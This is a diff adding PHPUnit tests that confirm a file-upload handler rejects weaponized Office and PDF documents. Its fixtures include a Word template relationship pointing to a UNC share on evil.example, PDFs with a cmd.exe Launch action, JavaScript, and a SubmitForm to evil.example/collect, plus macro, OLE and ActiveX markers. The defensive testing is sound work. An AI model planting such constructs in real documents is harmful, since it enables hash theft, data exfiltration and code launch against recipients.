@@ -214,4 +214,205 @@ class UploadSecurityTest extends TestCase
             $this->assertSame(422, $e->getResponse()->getStatusCode());
         }
     }
+
+    /**
+     * A minimal-but-structurally-honest OOXML container — finfo resolves
+     * the real OOXML mime only when the right top-level parts exist, so
+     * the fixtures carry the parts detection actually keys on.
+     */
+    private function ooxmlFile(string $ext, array $extraParts = []): UploadedFile
+    {
+        [$mainPart, $contentType, $mainBytes] = match ($ext) {
+            'docx' => ['word/document.xml', 'application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml',
+                '<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p/></w:body></w:document>'],
+            'xlsx' => ['xl/workbook.xml', 'application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml',
+                '<workbook xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"/>'],
+            'pptx' => ['ppt/presentation.xml', 'application/vnd.openxmlformats-officedocument.presentationml.presentation.main+xml',
+                '<p:presentation xmlns:p="http://schemas.openxmlformats.org/presentationml/2006/main"/>'],
+        };
+
+        $parts = [
+            '[Content_Types].xml' => '<?xml version="1.0"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Override PartName="/' . $mainPart . '" ContentType="' . $contentType . '"/></Types>',
+            '_rels/.rels' => '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="' . $mainPart . '"/></Relationships>',
+            $mainPart => $mainBytes,
+        ] + $extraParts;
+        // finfo's xlsx magic needs a sheet part in addition to workbook+rels.
+        if ($ext === 'xlsx' && ! isset($parts['xl/worksheets/sheet1.xml'])) {
+            $parts['xl/worksheets/sheet1.xml'] = '<worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main"/>';
+        }
+
+        $path = tempnam(sys_get_temp_dir(), 'up');
+        $zip = new \ZipArchive();
+        $zip->open($path, \ZipArchive::OVERWRITE);
+        foreach ($parts as $name => $content) {
+            $zip->addFromString($name, $content);
+        }
+        $zip->close();
+
+        return new UploadedFile($path, 'doc.' . $ext, null, null, true);
+    }
+
+    private function assertRejected422(UploadedFile $file, string $preset, array $ctx = []): void
+    {
+        try {
+            SecureUpload::handle($file, $preset, $ctx);
+            $this->fail('weaponized payload was accepted');
+        } catch (HttpResponseException $e) {
+            $this->assertSame(422, $e->getResponse()->getStatusCode());
+        }
+    }
+
+    public function test_docx_with_macro_project_is_rejected(): void
+    {
+        $this->assertRejected422(
+            $this->ooxmlFile('docx', ['word/vbaProject.bin' => 'VBA']), 'attachment');
+    }
+
+    public function test_docx_with_external_relationship_is_rejected(): void
+    {
+        // Remote template injection / UNC hash-leak lives in .rels content.
+        $this->assertRejected422($this->ooxmlFile('docx', [
+            'word/_rels/document.xml.rels' => '<?xml version="1.0"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="\\\\evil.example\\share\\t.dotm" TargetMode="External"/></Relationships>',
+        ]), 'attachment');
+    }
+
+    public function test_docx_with_ole_embedding_is_rejected(): void
+    {
+        $this->assertRejected422(
+            $this->ooxmlFile('docx', ['word/embeddings/oleObject1.bin' => 'OLE']), 'attachment');
+    }
+
+    public function test_docx_with_activex_is_rejected(): void
+    {
+        $this->assertRejected422(
+            $this->ooxmlFile('docx', ['word/activeX/activeX1.xml' => '<ax/>']), 'attachment');
+    }
+
+    public function test_xlsx_with_external_link_is_rejected(): void
+    {
+        $this->assertRejected422(
+            $this->ooxmlFile('xlsx', ['xl/externalLinks/externalLink1.xml' => '<externalLink/>']), 'attachment');
+    }
+
+    public function test_xlsx_with_connection_definitions_is_rejected(): void
+    {
+        $this->assertRejected422(
+            $this->ooxmlFile('xlsx', ['xl/connections.xml' => '<connections/>']), 'attachment');
+    }
+
+    public function test_pptx_with_webextension_is_rejected(): void
+    {
+        // Taskpane add-ins host remote HTML/JS inside the document.
+        $this->assertRejected422(
+            $this->ooxmlFile('pptx', ['ppt/webExtensions/webextension1.xml' => '<we/>']),
+            'media', ['media_type' => 'Document']);
+    }
+
+    public function test_clean_office_files_are_stored(): void
+    {
+        foreach (['docx', 'xlsx', 'pptx'] as $ext) {
+            $stored = SecureUpload::handle(
+                $this->ooxmlFile($ext),
+                $ext === 'pptx' ? 'media' : 'attachment',
+                $ext === 'pptx' ? ['media_type' => 'Document'] : []);
+            $this->assertTrue(Storage::disk('local')->exists($stored->storage_key), "$ext was not stored");
+        }
+    }
+
+    public function test_cfb_container_named_docx_is_rejected(): void
+    {
+        // Encrypted OOXML (and renamed legacy .doc) are CFB files — they
+        // can never resolve the OOXML mime, so the MIME gate kills them
+        // before part inspection. The rejection is pinned either way.
+        $cfb = "\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1" . str_repeat("\x00", 512);
+        $this->assertRejected422(
+            $this->fileWithBytes($cfb, 'locked.docx', 'application/vnd.openxmlformats-officedocument.wordprocessingml.document'),
+            'attachment');
+    }
+
+    public function test_pdf_with_javascript_is_rejected(): void
+    {
+        $pdf = "%PDF-1.4\n1 0 obj<</Type/Catalog/OpenAction 2 0 R>>endobj\n2 0 obj<</S/JavaScript/JS(app.alert('x'))>>endobj\n%%EOF\n";
+        $this->assertRejected422($this->fileWithBytes($pdf, 'x.pdf', 'application/pdf'), 'attachment');
+    }
+
+    public function test_pdf_with_launch_action_is_rejected(): void
+    {
+        $pdf = "%PDF-1.4\n1 0 obj<</Type/Action/S/Launch/F(cmd.exe)>>endobj\n%%EOF\n";
+        $this->assertRejected422($this->fileWithBytes($pdf, 'x.pdf', 'application/pdf'), 'attachment');
+    }
+
+    public function test_pdf_with_embedded_files_is_rejected(): void
+    {
+        $pdf = "%PDF-1.4\n1 0 obj<</Names<</EmbeddedFiles 2 0 R>>>>endobj\n%%EOF\n";
+        $this->assertRejected422($this->fileWithBytes($pdf, 'x.pdf', 'application/pdf'), 'attachment');
+    }
+
+    public function test_pdf_with_submit_form_action_is_rejected(): void
+    {
+        $pdf = "%PDF-1.4\n1 0 obj<</S/SubmitForm/F<</FS/URL/F(http://evil.example/collect)>>>>endobj\n%%EOF\n";
+        $this->assertRejected422($this->fileWithBytes($pdf, 'x.pdf', 'application/pdf'), 'attachment');
+    }
+
+    public function test_clean_pdf_is_stored(): void
+    {
+        $pdf = "%PDF-1.4\n1 0 obj<</Type/Catalog/Pages 2 0 R>>endobj\n2 0 obj<</Type/Pages/Kids[3 0 R]/Count 1>>endobj\n%%EOF\n";
+        $stored = SecureUpload::handle($this->fileWithBytes($pdf, 'x.pdf', 'application/pdf'), 'attachment');
+        $this->assertTrue(Storage::disk('local')->exists($stored->storage_key));
+    }
+
+    public function test_pdf_key_in_literal_text_does_not_false_positive(): void
+    {
+        // A title string mentioning the token must NOT match — the
+        // delimiter lookahead only accepts real name-key boundaries.
+        $pdf = "%PDF-1.4\n1 0 obj<</Title(Notes on /JavaScript0and forms)>>endobj\n%%EOF\n";
+        $stored = SecureUpload::handle($this->fileWithBytes($pdf, 'x.pdf', 'application/pdf'), 'attachment');
+        $this->assertTrue(Storage::disk('local')->exists($stored->storage_key));
+    }
+
+    public function test_legacy_office_vba_markers_are_rejected(): void
+    {
+        // Synthetic CFB fails the .doc MIME gate before inspection, so the
+        // marker scan is exercised directly on the private inspector.
+        $inspect = new \ReflectionMethod(SecureUpload::class, 'inspectPayload');
+        $inspect->setAccessible(true);
+
+        $path = tempnam(sys_get_temp_dir(), 'up');
+        file_put_contents($path, "\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1" . str_repeat("\x00", 256)
+            . mb_convert_encoding('_VBA_PROJECT_CUR', 'UTF-16LE', 'ASCII') . str_repeat("\x00", 256));
+        try {
+            $inspect->invokeArgs(null, [$path, 'doc']);
+            $this->fail('UTF-16LE VBA marker was accepted');
+        } catch (HttpResponseException $e) {
+            $this->assertSame(422, $e->getResponse()->getStatusCode());
+        }
+
+        file_put_contents($path, str_repeat("\x00", 256) . '_VBA_PROJECT_CUR' . str_repeat("\x00", 256));
+        try {
+            $inspect->invokeArgs(null, [$path, 'xls']);
+            $this->fail('ASCII VBA marker was accepted');
+        } catch (HttpResponseException $e) {
+            $this->assertSame(422, $e->getResponse()->getStatusCode());
+        }
+
+        // A clean CFB payload must pass the same inspector untouched.
+        file_put_contents($path, "\xD0\xCF\x11\xE0\xA1\xB1\x1A\xE1" . str_repeat("\x00", 512));
+        $inspect->invokeArgs(null, [$path, 'doc']);
+    }
+
+    public function test_text_payload_still_stores_uninspected(): void
+    {
+        $stored = SecureUpload::handle(
+            $this->fileWithBytes("plain notes\n", 'notes.txt', 'text/plain'), 'attachment');
+        $this->assertTrue(Storage::disk('local')->exists($stored->storage_key));
+    }
+
+    public function test_ctx_allowlist_cannot_escape_the_mime_map(): void
+    {
+        // 'xyz' passes the ctx allowlist but has no EXT_MIMES entry — an
+        // unmapped extension can't be content-verified, so it's rejected
+        // even though the caller explicitly allowed it.
+        $file = $this->fileWithBytes('payload', 'x.xyz', 'application/octet-stream');
+        $this->assertRejected422($file, 'document', ['mimes' => ['xyz']]);
+    }
 }
